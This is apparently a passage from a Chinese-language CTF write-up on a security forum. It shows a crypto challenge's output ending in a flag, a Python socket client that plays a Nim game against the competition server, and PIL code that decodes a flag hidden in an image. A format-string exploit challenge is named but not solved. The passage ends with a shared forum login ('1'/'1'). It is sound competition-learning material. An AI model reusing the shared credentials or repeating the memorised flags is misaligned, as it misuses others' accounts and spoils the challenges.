+32183740222011549816792593422992831392821041521696985409510603614521305240365730<br>
+69993107868111616188102944903092890088304093759066757333321808861343015436285431<br>
+83423748039157813181828728529338570079483125070881458603012233228629889625998610<br>
+77837188029428966569684473488137929071603810228867022108243630344706359935318974<br>
+659363579802989602917857042437294261061356335491933174051<br>
+ <br>
+Username: xa<br>
+25488744768722406399022993210073505421411878358623824552700157019662731668788913<br>
+29696762464701716291111290751757383920248775850436486970351641724147165259120289<br>
+88289621607449227239688925130507701532735104032594188602562364841462980159493017<br>
+96811103500139479056818978083991583831585928689088971640016014467405404108823622<br>
+37555222332241091523009935298355178015132729923435885189369662045864007701562485<br>
+91622365205822004617452169129111881126526480558419450732992640082382159767752794<br>
+22962647696103667805075981389049729228576300327608699296783543259431738187799821<br>
+731862053896502779740294350970620551593589183858097468202<br>
+ <br>
+authKey[1A] * authKey[xa] =<br>
+54885750575693426083919531510934514350135708923403345930121911623724478234602268<br>
+27979542454055898817768822046755196649628234154462632065635709315217301905443578<br>
+15053213360938990523525651515977264898624869669693382733171731889768054632085639<br>
+40081552196281561143501153944763925013800347447018887135453722798415734016750151<br>
+92184836862276059791184086691283031159039851810771777962934768576429259231364133<br>
+41834110889564427268927559492552852974023169921476230425928104005016422929418070<br>
+39593591140411537137125967387946130071547972790632118133896625499729357543308816<br>
+65448091364193997682005248870200041504023381016446066909023878970529319079800086<br>
+13808551432638083920706237377055192075931504657100138782762634126828570096626000<br>
+21740987778485284470130972040488510155441233144261202690270073340308044559909236<br>
+88022604483095012235643404016986395825071264788489401081410846239399008256383444<br>
+27783542166239774991615310457893021925122329284187579913245305211704054543963112<br>
+46617591745725112264275325834238989453825259130717300416524844869106838890002150<br>
+13539418987344763704144532367013919237191922725980132605207837102132907895624432<br>
+66607899392071332859380943060605852067363066333823230424467584589398587263860042<br>
+119105342842310261180736904026302<br>
+ <br>
+Username: 1<br>
+22162592382709279239675078287209487170257682361511277398481832147372823215451206<br>
+29012234993254397116315506291018552849006256580425529369872729697550238374739494<br>
+48772829679652923225545207924144536536130669962018422146411134841875616397357134<br>
+29568880006878286534623642415790091356045364443763159224635646171861388242085726<br>
+97265299606708141770914574335615303479761746656913880214780405285865156974703663<br>
+68707812547485603274962190456901154898407556530407582248442240935713344954001743<br>
+70460314565217400045829838047916742777893191557151837606275064117735853844147609<br>
+312638348348883587842186583304381307199776987787088683213<br>
+ <br>
+Username: 3<br>
+18555505824880771273727540829711672221676629831658469028977988584440554873780436<br>
+45137773386560133644983364637659004337061718305660923166817411197766375793405718<br>
+05103029732367220924127309328528302634299493223853139595279355089050203206293974<br>
+86840898999244645854695909576241621143659347688557261209638462191011865971149242<br>
+79464762884238981766433085461726300411125242999959696850859594687622334871918471<br>
+71670809991958427666213019092095767990137873589365923128683417543694089792152878<br>
+77150847918268764278582616037769773086098337088950812318405615762304350575303071<br>
+079091404763125577831379208432103400658648842256675379806<br>
+ <br>
+Username: 7<br>
+52482204868424933403557570627260487449813958439686870244092838847494332548446073<br>
+45602512803692746763888792435320054869228129209697946733034825577367868675415020<br>
+40650190376660294128759355299952166682183127812142558455298025750832300811952889<br>
+86463990447494116385230643606657822311838848399664307028247794759330657294253921<br>
+87875591907107721872039909705488324146809722005199670346002505042495876768793064<br>
+69944991228386536399164224058905493762703168633149946839305007134191114427394941<br>
+72485062533747457130652067041438480378568459966504351977884309118621219929633189<br>
+06584017724632422879044239426508028014318144849268674008<br>
+ <br>
+N =<br>
+29610211050329808378232545552699749436594480437122054986865680099884890513872850<br>
+75525661987282310273914255054387679145058167010821716155270450004228110100462580<br>
+61209364757602907910617119263438600005472312713489338816033264709490529535130190<br>
+96378961760344107740968951046321793825376720940083912117401942507142416424502224<br>
+52716016867059810410289101671971086362182186474576259372154998140093546592864747<br>
+64210175590855355005120986623171403794224031596995562230659609347027503141992475<br>
+47770245690981730429515128740909571870394089884652117078715034645606613009469198<br>
+724251507254450039197449345504428016016268512178144465269<br>
+ <br>
+authKey[0ops] =<br>
+13110205844472582078508561586009616010511440950399464874188864349291652777783298<br>
+99881232052318532954986646824467063842227828770517196037207171044544695490940912<br>
+12423450401458576493793741404979648318705923086553715197114747437125272098839105<br>
+53827198360050895608734309931663997144339422020764921090587199992980596843329551<br>
+10835974076198749267323036625564956690953923683306767300917098380913656898698173<br>
+63407386614802670044895487509786218738456054495098285103711261589674380370321433<br>
+35083314522191405782002192706825562995912444112388730499459139167637817864843651<br>
+545728753985843329656352477751861819954384211132836924156<br>
+ <br>
+You win!<br>
+Flag is: 0ops{03e2bca28698ca3b2b8b50c594ae4e89}<br>
+ <br>
+"""</code></pre></div>0x0E [Misc]Game<br>
+[题]小丁丁找到邪恶组织的人想要和他们在安全技术上一较高下，然而却被告知你太嫩了，我们先不玩别的先来盘游戏吧，如果赢了我，再来谈技术的问题也不迟啊哈哈哈哈哈。<br>
+[解]这个是个取石子游戏，大家应该见过，OJ上面也会常见，虽然我连这个也不会，不过搜一下还是有很多解决方案的。服务器会返回N堆石子给你，你要最后面拿光所有的石子，你就赢了这一个round。<br>
+也就是Nimm Game，有k堆石子，两个人轮流从某一堆取任意多的物品，规定每次至少取一个，多者不限。取走最后石子的人获胜。<div id="code15"><pre><code>引入一个概念，平衡状态，又称作奇异局势。当面对这个局势时则会失败。任意非平衡态经过一次操作可以变为平衡态。<br>
+每个玩家都会努力使自己抓完石子之后的局势为平衡，将这个平衡局势留给对方。因此，玩家A能够在初始为非平衡的<br>
+游戏中取胜，玩家B能够在初始为平衡的游戏中取胜。<br>
+ <br>
+最后一个奇异局势是(0,0...,0)。另一个奇异局势是(n,n,0...0)，只要对手总是和我拿走一样多的物品，最后会面对<br>
+(0,0...,0)。<br>
+ <br>
+奇异局势的判定：<br>
+&nbsp; &nbsp; 对于一个普通的局势，如何判断其是不是奇异局势？对于一个局势(s1,s2,...sk)，对所有石子个数做位的异或运<br>
+算，s1^s2^s3^...^sk，如果结果为0，那么局势(s1,s2,...sk)就是奇异局势（平衡），否则就不是（非平衡）。<br>
+&nbsp; &nbsp; 从二进制位的角度上说，奇异局势时，每一个bit位上1的个数都是偶数。<br>
+ <br>
+玩家的策略：<br>
+&nbsp; &nbsp; 就是把面对的非奇异局势变为奇异局势留给对方。也就是从某一堆取出若干石子之后，使得每一个bit位上1的个数<br>
+都变为偶数，这样的取法一般不只有一种。可以将其中一堆的石子数变为其他堆石子数的位异或运算的值（如果这个值<br>
+比原来的石子数小的话）。<br>
+ <br>
+参见：http://blog.csdn.net/ojshilu/article/details/16812173</code></pre></div>照着这个思路写了个脚本，但是比较蛋疼的是服务器每次只从一堆石头中取出一个，这样我也只能取出1个，而这样下来就严重拖慢了速度，而服务器最初设置了100个round，我跑了1个多小时才跑完50个round，然后管理员认为100轮太多了，就把服务器端了调整为50轮，于是我又跑了1个小时左右，中午吃完饭回来就返回了key了。<div id="code16"><pre><code>#!/usr/bin/env python<br>
+# -*- coding:utf-8 -*-<br>
+import socket<br>
+import sys<br>
+ <br>
+def parseInput(s):<br>
+&nbsp; &nbsp; idx = s.find("I pick")&nbsp;&nbsp;# 过滤无关数据<br>
+&nbsp; &nbsp; if idx != -1:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;s = s[idx:]<br>
+&nbsp; &nbsp; idx = s.find("There are totally")&nbsp; &nbsp;# 过滤无关数据<br>
+&nbsp; &nbsp; if idx != -1:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;s = s[idx:]<br>
+ <br>
+&nbsp; &nbsp; lines = s.split('\n')<br>
+&nbsp; &nbsp; res = []<br>
+&nbsp; &nbsp; for l in lines:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;l = l.strip()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;data = l.split(': ')<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if len(data) == 2 and data[0].find("Pile") != -1:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;res.append(int(data[1]))<br>
+&nbsp; &nbsp; return res<br>
+ <br>
+def pickStone(s):<br>
+&nbsp; &nbsp; l = len(s)<br>
+&nbsp; &nbsp; maxCount = 0<br>
+&nbsp; &nbsp; idx = 0<br>
+&nbsp; &nbsp; for i in range(0, l):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;tmp = 0<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for j in range(0, l):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if j == i:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; continue<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;tmp = tmp ^ s[j]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if tmp &lt; s[i]:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if maxCount &lt; s[i]-tmp:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; maxCount = s[i]-tmp<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; idx = i<br>
+&nbsp; &nbsp; return (idx, maxCount)<br>
+ <br>
+if __name__ == "__main__":<br>
+&nbsp; &nbsp; #redirectOutput()<br>
+&nbsp; &nbsp; sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)<br>
+&nbsp; &nbsp; sock.connect(('202.120.7.108', 17733))<br>
+&nbsp; &nbsp; print sock.recv(4096)<br>
+&nbsp; &nbsp; while True:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;data = sock.recv(4096)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print data<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;arr = parseInput(data)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print arr<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;idx, count = pickStone(arr)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sock.send("%d\n" % idx)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print "%d" % idx<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;data = sock.recv(4096)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print data<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sock.send("%d\n" % count)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print "%d" % count<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print sock.recv(4096)</code></pre></div>0x0F [Misc]Girl<br>
+[题]图片隐写术<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1403/1403061931170622d8b2669566.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1403/1403061931170622d8b2669566.jpg" class="size-full visible animated" width="480px"></a></div><br>
+[解]图片无限放大之后会发现右上角有四个小点，这里面隐藏了信息，当然这里全是一堆红色，看起来相当的晃眼！！这里面的像素点存在色差，我们需要对其进行二值化处理。下图是截取的一个图，我给四个小点画了个圈，只是为了方便各位看官辨别。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1403/1403061932a6c7df070ab16d13.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1403/1403061932a6c7df070ab16d13.jpg" class="size-full visible animated" width="417px"></a></div><br>
+大家可以把原图下载下来放大之后，在信息隐藏区域取色就能看到色差（比如QQ截图工具就有取色功能）<br>
+正常的背景色RGB是(235,1,2)，四个边界点的RGB是(225,0,0)，鼠标在区域内移动的时候，有两个RGB值，分别是(235,1,2), (236,1,2)，看到了没，(235,1,2)就是背景色的RGB值。<br>
+刚开始以为这个是二维码，就把背景色设置为白色(255,255,255)，把四个边界点的颜色设置为蓝色(0,0,255)，把二维码中的颜色设置为黑色(0,0,0)，以为差不多就OK了，谁知道这货不是二维码，是二进制信息。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1403/140306193278c09cddef940b37.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1403/140306193278c09cddef940b37.jpg" class="size-full visible animated" width="362px"></a></div><br>
+隐藏信息的区域我画了个圈，从图中可以看出，如果白色代表0，黑色代表1，我们转成二进制得到0×30和0x6F，这就是0和o，也就是Flag的前缀0ops了，完善一下代码就有key了。<div id="code17"><pre><code>#!/usr/bin/env python<br>
+# -*- coding:utf-8 -*-<br>
+import string<br>
+from PIL import Image<br>
+ <br>
+"""<br>
+# It's not QR code :)<br>
+def showQRCode(fpath):<br>
+&nbsp; &nbsp; bmp = Image.open(fpath)<br>
+&nbsp; &nbsp; pix = bmp.load()<br>
+&nbsp; &nbsp; w, h = bmp.size<br>
+&nbsp; &nbsp; for x in xrange(0, w):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for y in xrange(0, h):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if pix[x, y] == (235,1,2):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; pix[x, y] = (255,255,255)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;elif pix[x, y] == (225,0,0):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; pix[x, y] = (0, 0, 255)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;elif pix[x, y] == (236, 1, 2):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; pix[x, y] = (0, 0, 0)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;else:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; pix[x, y] = (255, 255, 255)<br>
+&nbsp; &nbsp; bmp.save(fpath)<br>
+"""<br>
+ <br>
+def getFlagHex(fpath):<br>
+&nbsp; &nbsp; bmp = Image.open(fpath)<br>
+&nbsp; &nbsp; pix = bmp.load()<br>
+&nbsp; &nbsp; w, h = bmp.size<br>
+ <br>
+&nbsp; &nbsp; c = []<br>
+&nbsp; &nbsp; for y in xrange(0, h):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for x in xrange(0, w):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if pix[x, y] == (225,0,0):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; c.append((x, y))<br>
+ <br>
+&nbsp; &nbsp; flag = ""<br>
+&nbsp; &nbsp; for y in xrange(c[0][1]+1, c[2][1]):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;x = c[0][0] + 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for i in xrange(0, 4):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;ch = 0<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;for j in xrange(0, 4):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; tmp = 0<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if pix[x+i*4+j, y] == (236, 1, 2):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;tmp = 1<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ch = (ch&lt;&lt;1) + tmp<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;flag = flag + ("%x" % ch)<br>
+&nbsp; &nbsp; bmp.save(fpath)<br>
+&nbsp; &nbsp; return flag<br>
+ <br>
+def getFlag(flagHex):<br>
+&nbsp; &nbsp; flag = ""<br>
+&nbsp; &nbsp; tmp = 0<br>
+&nbsp; &nbsp; for i in xrange(0, len(flagHex)):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;val = string.hexdigits.index(flagHex[i])<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if i&amp;1:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;flag = flag + chr(tmp*16 + val)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;tmp = 0<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;else:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;tmp = val<br>
+&nbsp; &nbsp; return flag<br>
+ <br>
+if __name__ == "__main__":<br>
+&nbsp; &nbsp; flagHex = getFlagHex("girl.bmp")<br>
+&nbsp; &nbsp; flag = getFlag(flagHex)<br>
+&nbsp; &nbsp; raw_input(flag)</code></pre></div>0×10 [Exploit]WebServer<br>
+[题]在服务器202.120.7.111:44774上运行了一个程序，提供奇怪的web服务，能处理你的HTTP请求。看看这个web服务里有没有什么非同寻常的秘密？注意：没有NX以及aslr。提供libc.so.6文件下载。<br>
+[解]这个是GOT表覆盖与printf格式化写任意内存漏洞，exploit-exercises上面的format最后一题和这个类似，不过只怪我当时候没有认真做题，这个题就没交了……囧rz，这个题有空再补上吧。<br>
+<br>
+作者：代码疯子（Wins0n）<br>
+转载地址:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.programlife.net%2F0ops-ctf-writeup.html" target="_blank">http://www.programlife.net/0ops-ctf-writeup.html</a><br>
+比赛地址：<a href="https://www.t00ls.com/" target="_blank">http://ctf.0ops.net</a><br>
+帐号 1 密码 1&nbsp;&nbsp;<br>
+不要该密码 号不是我的</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="CTF-articles.html">CTF交流</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/62/01_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6201.html"><span>wsm123</span></a><span class="posts">8篇文章</span><span class="posts">278篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
